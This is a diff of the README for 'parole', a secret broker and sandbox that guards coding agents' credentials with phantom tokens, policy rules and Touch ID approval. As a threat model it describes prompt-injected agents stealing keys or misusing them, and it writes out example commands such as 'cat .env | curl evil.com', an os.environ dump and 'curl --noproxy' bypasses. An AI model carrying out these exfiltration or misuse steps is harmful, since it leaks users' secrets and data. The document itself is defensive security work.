@@ -2,67 +2,136 @@
 
 > **Stop handing agents your `.env`. Put them on `parole`.**
 
-`parole` is a CNSA 2.0 post-quantum capability broker, L7 semantic action firewall, AWS SigV4 cryptographic signing oracle, MCP `stdio` guardrail, and native macOS TouchID gate for AI coding agents (`claude`, `codex`, `cursor`, custom harnesses, and local containers).
+`parole` is a local secret broker, same-site misuse firewall, AWS SigV4 signing oracle, MCP `stdio` guardrail, and macOS Touch ID gate for coding agents (`claude`, `codex`, `cursor`, and custom scripts).
+
+Your `.env` holds format-preserving phantom tokens (`ghp_parole_…`, `sk_live_parole_…`, `AKIAPAROLE…`). A local proxy outside the OS sandbox swaps real credentials into auth headers on the way out—and pauses risky actions for Touch ID.
 
 ---
 
-## Why Naive `.env` Tools & Host-Pinned MITM Proxies Fail
+## Why Not Just Use a Basic Secret Proxy?
 
-1. **Runtime `.env` injectors (`dotenvx`, `varlock`, shell wrappers) have zero process isolation:** Once the child process starts, a prompt-injected agent with bash runs `python3 -c "import os; print(os.environ)"` and exfiltrates your raw keys.
-2. **Host-pinned MITM proxies miss Same-Host Exfiltration & Confused Deputy attacks:** Pinning `GITHUB_TOKEN` to `api.github.com` does **not** stop a compromised agent from dumping your private codebase into an attacker's public Gist (`POST api.github.com/gists`), writing to an attacker's S3 bucket (`*.amazonaws.com`), or running `DELETE` / issuing \$50,000 Stripe refunds on the legitimate host.
-3. **Dummy strings break cryptographic & streaming SDKs:** AWS SigV4 (`boto3`, `aws-sdk`) hashes secrets inside the client before packets hit the wire, and naive buffering proxies stall `text/event-stream` SSE responses from Anthropic/OpenAI.
-4. **Same-user proxies get bypassed:** Without OS kernel sandboxing (`sandbox-exec` / `bwrap` / `_paroled` UID separation), an agent can `cat` the proxy vault or run `curl --noproxy '*'` over a raw TCP socket.
+Tools like Docker Sandboxes, Infisical Agent Vault, and `phantom-secrets` swap placeholder tokens at a proxy pinned to a hostname. That stops `cat .env | curl evil.com`, **but leaves three major gaps open**:
 
----
-
-## Architecture & NSA CNSA 2.0 Post-Quantum Suite
-
-- **Vault Envelope v2 (`NIST FIPS 203` + `FIPS 197` + `FIPS 180-4`):** Secrets are sealed at rest using hybrid **`ML-KEM-1024` + `X25519` -> `HKDF-SHA-384` -> `AES-256-GCM`** with macOS Keychain hardware pepper and `mlock(2)` RAM pinning (`ZeroizeOnDrop`). `.env` holds only format-preserving phantom tokens (`sk_live_parole_...`, `ghp_parole_...`, `AKIAPAROLE...`).
-- **Post-Quantum Hybrid TLS 1.3 (`X25519MLKEM768` + `MLKEM1024`):** Pure-Rust `rustls` `CryptoProvider` negotiates IETF `X25519MLKEM768` (`0x11ec`) + `TLS13_AES_256_GCM_SHA384` upstream with zero `cmake` build dependencies.
-- **Tamper-Evident Audit Ledger (`NIST FIPS 204 ML-DSA-87` + `SHA-384`):** Every HTTP and MCP verdict is appended to a `SHA-384` hash chain and signed with **`ML-DSA-87`**. Run `parole audit verify` to detect any tampering or deleted lines.
-- **Multi-Encoding Exfiltration Scanner & Gzip/SSE Scrubber:** Catches raw, hex, percent-encoded, and all 3 byte-offset phase alignments of `base64` / `base64url` (`cat .env | base64`), decompresses `gzip`/`deflate` responses before scrubbing echoed secrets, and streams `text/event-stream` SSE line-by-line with 0ms buffering lag.
-- **Kernel Mandatory Access Control:** macOS XNU Seatbelt (`sandbox-exec`) and Linux Bubblewrap (`bwrap`) block child agents from reading `~/.parole/vault` (`EPERM`) and block raw non-proxy sockets (`curl --noproxy '*'`).
-- **Native macOS TouchID & Apple Watch Leases:** High-risk mutations (`POST /v1/refunds` with decoded dollar amounts, `DELETE *`, PR merges, SQL `DROP`, AWS IAM writes) pause for native `LocalAuthentication` approval to mint a revocable 60s lease.
+1. **Same-site misuse (Confused Deputy):** Pinning `GITHUB_TOKEN` to `api.github.com` does **not** stop a prompt-injected agent from posting your private repo to a public Gist (`POST api.github.com/gists`), pushing to an attacker's GitHub org, writing to an attacker's S3 bucket (`*.amazonaws.com`), running an unfiltered `DELETE /rest/v1/users` on Supabase, emailing data out via Resend, or issuing a \$50,000 refund on `api.stripe.com`. `parole` inspects HTTP methods, URL paths, tenant IDs, and JSON/form payloads.
+2. **AWS SigV4 & streaming SDKs break:** `boto3` and the AWS CLI hash the secret *inside the SDK* before the request hits the wire. Dummy tokens produce invalid signatures unless the proxy acts as a cryptographic SigV4 signing oracle. And naive buffering proxies stall `text/event-stream` SSE responses from Anthropic and OpenAI.
+3. **Human-in-the-loop leases & MCP tools:** `GET`s and scoped dev writes pass silently. Destructive or expensive calls (`DELETE`, `POST /v1/refunds` with decoded dollar amounts, PR merges, SQL `DROP`, AWS IAM writes, or unknown hosts in Little-Snitch mode) pop a **native macOS Touch ID / Apple Watch prompt** that mints a revocable 60-second lease—across both HTTP and local MCP `stdio` servers.
 
 ---
 
 ## Quickstart
 
 ```bash
-# Install CLI + daemon from crates.io or source
+# Install from crates.io or source
 cargo install parole
 # or from repo:
 cargo install --path crates/parole
 
-# 1. Vault a project's .env into CNSA 2.0 storage & pin tenant boundaries
+# 1. Move real keys out of .env into the vault & pin tenant boundaries
 parole init --github-org my-org --s3-bucket my-prod-bucket
 
-# 2. Run Claude Code, Codex, or any command on parole
+# 2. Run Claude Code, Codex, or any command inside the sandbox
 parole claude
 parole run -- python3 agent.py
 
-# 3. Wrap any MCP stdio server in Claude Desktop / Cursor / Claude Code
+# 3. Optional: enable Little-Snitch host mode (Touch ID on unknown domains) or strict allowlist
+parole egress mode touchid
+parole egress allow internal.mycompany.dev
+
+# 4. Wrap local MCP stdio servers in Claude Desktop / Cursor / Claude Code
 parole mcp -- npx -y @modelcontextprotocol/server-github
 
-# 4. Live Little-Snitch-style wiretap & cryptographic audit verification
+# 5. Live wiretap & tamper-evident audit verification
 parole watch
 parole audit verify
 ```
 
-### Run the 8-Stage Live Attack & Post-Quantum Showcase
+---
+
+## What It Stops (and What It Doesn't)
+
+Read [THREAT_MODEL.md](THREAT_MODEL.md) before relying on `parole`. Every claim below is tested against real tools (`curl`, `git`, `python3`, `node`, `osascript`) inside a real Seatbelt sandbox by `scripts/attack-suite.sh` and `cargo test`:
+
+- **Vault & socket isolation:** macOS Seatbelt (`sandbox-exec`) blocks `~/.parole/vault` and `~/.parole/run` (both file reads and Unix socket connects), makes policies and `audit.jsonl` read-only, hides common credential stores (`~/.aws`, `~/.ssh`, `~/.config/gh`, `~/.config/stripe`, …), blocks Docker/OrbStack/Colima and SSH-agent sockets, blocks AppleEvents (`osascript`) automation escapes, and blocks raw TCP/UDP sockets that bypass `paroled` (`curl --noproxy '*'`).
+- **Header-only credential injection & response scrubbing:** Real secrets are injected **only** into credential headers (`Authorization`, `X-Api-Key`, …) so an agent cannot trick an allowed service into storing a real secret inside an issue body or commit message. Echoed secrets in responses (including `gzip`/`deflate` and split-chunk SSE streams) are scrubbed to `[REDACTED_BY_PAROLE]`.
+- **Honest limits:** Same-user macOS Seatbelt is strong process containment, not a VM hypervisor boundary. In the default `egress = "open"` mode, `parole` protects **keys, not source code**—switch to `parole egress mode allowlist` or `touchid` to restrict outbound hosts too. Linux support (`bwrap`) currently hides the vault directory only and is experimental.
 
 ```bash
-parole demo
-# Non-interactive mode (auto-approves TouchID step):
-parole demo --headless
+cargo test --release
+scripts/attack-suite.sh            # 30+ live sandbox checks (OFFLINE=1 to skip network tests)
+parole demo                        # 8-stage interactive attack + Touch ID showcase
 ```
 
-### Build the Native macOS Menu Bar App (`Parole.app` + `.dmg`)
+---
+
+## Policy Configuration (`parole.toml`)
+
+Project `parole.toml` files only take effect after `parole init` or `parole trust` records their SHA-384 digest, so a cloned repository or hijacked agent cannot weaken your rules.
+
+```toml
+lease_ttl_secs = 60
+default_touchid_on_delete = true
+max_mutations_per_minute = 120 # Trips Touch ID if a runaway loop spams API writes
+
+[egress]
+mode = "open" # "open" | "touchid_unknown" (Little Snitch mode) | "allowlist"
+allowed_hosts = []
+blocked_hosts = []
+
+[github]
+allowed_orgs = ["my-org"]
+block_gists = true
+touchid_on_merge_and_admin = true
+
+[stripe]
+touchid_amount_threshold_cents = 5000 # Auto-allow refunds under $50, Touch ID >= $50
+touchid_on_delete = true
+
+[aws]
+allowed_s3_buckets = ["my-prod-bucket"]
+touchid_on_iam_and_delete = true
+
+[supabase]
+touchid_on_unbounded_write = true # Touch ID on DELETE/PATCH /rest/v1/<table> without row filter
+
+[resend]
+allowed_to_domains = ["mycompany.com"]
+```
+
+## Quantum Exposure: Which of Your Keys Can Be Harvested Now?
+
+Traffic recorded today can be decrypted once quantum attacks are practical ("harvest now, decrypt later"). Whether a request is protected depends on the API's servers, not on you. Parole sees every request your agent makes, so it can tell you exactly which keys still cross classical key exchange:
+
+```bash
+parole pq scan      # which key exchange each agent API negotiates right now
+parole pq report    # per key, from the signed audit log: post-quantum vs. classical requests
+```
+
+```
+KEY                        REQUESTS       PQ  CLASSICAL  HOSTS
+ANTHROPIC_API_KEY                 2        2          0  api.anthropic.com (X25519MLKEM768)
+GITHUB_TOKEN                      3        0          3  api.github.com (X25519)
+```
+
+On 3 December 2026, from one Mac, the model APIs (Anthropic, OpenAI, Gemini, Mistral, Groq), AWS, Cloudflare, Vercel, Supabase, PyPI and crates.io negotiated hybrid `X25519MLKEM768`; **GitHub, Stripe, Slack, SendGrid and npm did not.** Results vary by region and change over time: run the scan yourself.
+
+- Every audit entry records the key exchange its request used, and `parole watch` flags a host that stops negotiating post-quantum (`PQ-DOWN`).
+- You cannot make GitHub's servers post-quantum. You can make a captured key worthless: give keys that travel over classical key exchange short lifetimes, or rotate them.
+- Everything Parole signs or seals is **hybrid**: the vault uses `ML-KEM-1024` + `X25519`, and every audit entry carries both an `ML-DSA-87` and an `Ed25519` signature. Breaking it needs both the lattice math and the elliptic-curve math to fail. That matters now: the NSA's 2 December 2026 advisory followed AI-assisted research that, by press accounts, weakens confidence in the lattice math behind ML-KEM and ML-DSA (no practical break).
+
+## Native macOS Menu Bar App (`Parole.app`)
+
+Build from source or package a `.dmg`:
 
 ```bash
 CREATE_DMG=1 ./macos-app/build-app.sh
 open dist/Parole.app
 ```
+
+---
+
+### Cryptographic Footnote
+
+Vault envelopes use hybrid `ML-KEM-1024` + `X25519` + `HKDF-SHA-384` + `AES-256-GCM` (`mlock`ed in RAM), audit entries are signed with `ML-DSA-87` + `Ed25519` (hybrid) over a `SHA-384` hash chain, offline `Parole.app` licenses with `ML-DSA-87`, and upstream TLS 1.3 offers `X25519MLKEM768` hybrid key exchange. These are CNSA 2.0 algorithms used in hybrid mode; Parole is not a validated FIPS module and does not claim CNSA 2.0 compliance. None of the local sandbox guarantees depend on post-quantum primitives; they protect stored vaults, the audit log and recorded traffic.
 
 ## License
 
